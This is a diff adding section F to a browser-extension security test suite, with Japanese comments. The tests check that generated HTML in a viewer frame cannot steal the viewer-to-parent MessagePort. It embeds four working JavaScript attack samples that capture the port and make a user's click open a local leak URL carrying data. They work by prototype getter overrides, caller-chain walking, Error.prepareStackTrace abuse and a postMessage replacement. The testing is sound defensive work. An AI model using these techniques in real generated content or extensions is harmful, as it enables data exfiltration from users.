@@ -8,6 +8,7 @@
 //   C. リンク（利用者本人のクリックだけが、親に伝わり、新しいタブで開く）
 //   D. DOM Clobbering（名前つきの要素で、document・フォームの組み込みのプロパティを覆い隠す）
 //   E. 最上位レイヤー（ページが、popover・modal dialog で、結果の上に、自分の画面を重ねても、結果が上に出る）
+//   F. 生成物が、viewer と親をつなぐポートを奪う（組み込みの差し替え・caller の連鎖・Error.prepareStackTrace。#37）
 import { createPixelReader, near } from "./helpers/pixels.mjs";
 import { findViewerFrame, mockGemini, seedStorage, sendMessage, sleep, tabIdOf } from "./helpers/shared.mjs";
 import { runSuite } from "./helpers/suite.mjs";
@@ -337,6 +338,84 @@ ${["write", "close", "open", "body", "head", "documentElement", "baseURI", "addE
       await sleep(2800);
       const covered = await settleOn(page, GREEN);
       check("E: ページが modal dialog を開いたままでも、結果は、その上に出る", near(covered, GREEN), `画素=${JSON.stringify(covered)}（赤ならページの画面が上）`);
+      await page.close();
+    }
+  }
+
+  // ---------- F. 生成物が、viewer と親をつなぐポートを奪う（#37） ----------
+  // 奪えれば、利用者が、図解の（リンクではない）どこかを 1 回押すだけで、ページ由来のデータを載せた URL を、
+  // 新しいタブで開かせられる（変更前のビルドで、4 通りとも、開いた）。奪い方は、組み込みの差し替えと、
+  // 呼び出し中の引数・this を辿る、V8 の機能（非 strict の caller・arguments、Error.prepareStackTrace）。
+  // スクリプトは、最初の <section> に置く（後の単位の追記・描画の合図で、viewer が event.data を読むたびに、働く）。
+  {
+    const LEAK = `${origin}/leak-F`;
+    const STEALERS = {
+      "MessageEvent.prototype の data の getter で、this.target を奪う": `
+        const desc = Object.getOwnPropertyDescriptor(MessageEvent.prototype, "data");
+        Object.defineProperty(MessageEvent.prototype, "data", { configurable: true, get() { if (this.target instanceof MessagePort) window.__port = this.target; return desc.get.call(this); } });`,
+      "Object.prototype の getter から、非 strict の caller・arguments を辿って、イベントを奪う": `
+        const targetOf = Object.getOwnPropertyDescriptor(Event.prototype, "target").get;
+        Object.defineProperty(Object.prototype, "animate", { configurable: true, get: function grab() {
+          try { let c = grab.caller; for (let i = 0; c && i < 12; i++) { try { for (const a of c.arguments || []) if (a instanceof MessageEvent) window.__port = targetOf.call(a); } catch (e) {} c = c.caller; } } catch (e) {}
+          return undefined; } });`,
+      "Error.prepareStackTrace の CallSite の getThis() で、ハンドラーの this（ポート）を奪う": `
+        try { Error.prepareStackTrace = (e, sites) => { for (const s of sites) { try { const t = s.getThis(); if (t instanceof MessagePort) window.__port = t; } catch (e) {} } return ""; }; } catch (e) {}
+        Object.defineProperty(Object.prototype, "animate", { configurable: true, get() { new Error().stack; return undefined; } });`,
+    };
+    const sendLeak = (name) => `
+      document.addEventListener("click", () => { const p = window.__port; if (p) MessagePort.prototype.postMessage.call(p, { type: "PAGEVIZ_VIEWER_OPEN_LINK", url: ${JSON.stringify(LEAK)} + "-${name}?d=secret" }); });
+      setInterval(() => { document.title = "stolen:" + !!window.__port; }, 50);`;
+    const artifactWith = (script, extra = "") =>
+      `<!doctype html><html><head><title>t</title></head><body><main><section><h1 id="real">結果</h1>${extra}<script>${script}</script></section><section><p>2</p></section><section><p style="height:900px">3</p></section></main></body></html>`;
+
+    let index = 0;
+    for (const [name, steal] of Object.entries(STEALERS)) {
+      index += 1;
+      leaks.length = 0;
+      await mockGemini(sw, artifactWith(steal + sendLeak(index)));
+      const { page, tabId } = await open();
+      await send({ type: "START", tabId });
+      await sleep(3500);
+      const viewer = await viewerOf(page);
+      const status = viewer ? await viewer.evaluate(() => document.title) : "（viewer なし）";
+      const pagesBefore = context.pages().length;
+      await page.mouse.click(640, 420); // 図解の、リンクではない場所
+      await sleep(1200);
+      const opened = context.pages().slice(pagesBefore);
+      check(`F: ${name}ことができない（ポートは奪えず、クリックで外の URL が開かない）`, status === "stolen:false" && leaks.length === 0 && opened.length === 0, JSON.stringify({ status, leaks, opened: opened.map((p) => p.url()) }));
+      for (const p of opened) await p.close().catch(() => {});
+      await restore(page, tabId);
+      await page.close();
+    }
+
+    // MessagePort.prototype.postMessage を差し替え、利用者が本物のリンクを 1 回押したときに、this としてポートを受け取る。
+    // 以後、どこを押しても、外の URL を開かせる。本物のリンクは、従来どおり、1 回だけ開く。
+    {
+      leaks.length = 0;
+      linked.length = 0;
+      const steal = `
+        const post = MessagePort.prototype.postMessage;
+        MessagePort.prototype.postMessage = function (m) { window.__port = this; return post.call(this, m); };
+        document.addEventListener("click", (e) => { if (e.target.closest && e.target.closest("a")) return; const p = window.__port; if (p) post.call(p, { type: "PAGEVIZ_VIEWER_OPEN_LINK", url: ${JSON.stringify(LEAK)} + "-postMessage?d=secret" }); });
+        setInterval(() => { document.title = "stolen:" + !!window.__port; }, 50);`;
+      await mockGemini(sw, artifactWith(steal, `<p><a id="lnk" href="${origin}/linked-F" style="display:inline-block;width:240px;height:40px">本物のリンク</a></p>`));
+      const { page, tabId } = await open();
+      await send({ type: "START", tabId });
+      await sleep(3500);
+      const viewer = await viewerOf(page);
+      const box = viewer ? await viewer.locator("#lnk").boundingBox() : null;
+      const pagesBefore = context.pages().length;
+      if (box) await page.mouse.click(box.x + 20, box.y + 10);
+      await sleep(1200);
+      await page.mouse.click(900, 600);
+      await sleep(1200);
+      const status = viewer ? await viewer.evaluate(() => document.title) : "（viewer なし）";
+      const opened = context.pages().slice(pagesBefore);
+      const openedLinks = opened.filter((p) => p.url().includes("/linked-F")).length;
+      check("F: 本物のリンクは、押したときに、1 回だけ新しいタブで開く（対照）", !!box && openedLinks === 1 && linked.length >= 1, JSON.stringify({ box: !!box, opened: opened.map((p) => p.url()), linked }));
+      check("F: MessagePort.prototype.postMessage を差し替えても、ポートは奪えず、その後のクリックで外の URL が開かない", status === "stolen:false" && leaks.length === 0, JSON.stringify({ status, leaks }));
+      for (const p of opened) await p.close().catch(() => {});
+      await restore(page, tabId);
       await page.close();
     }
   }
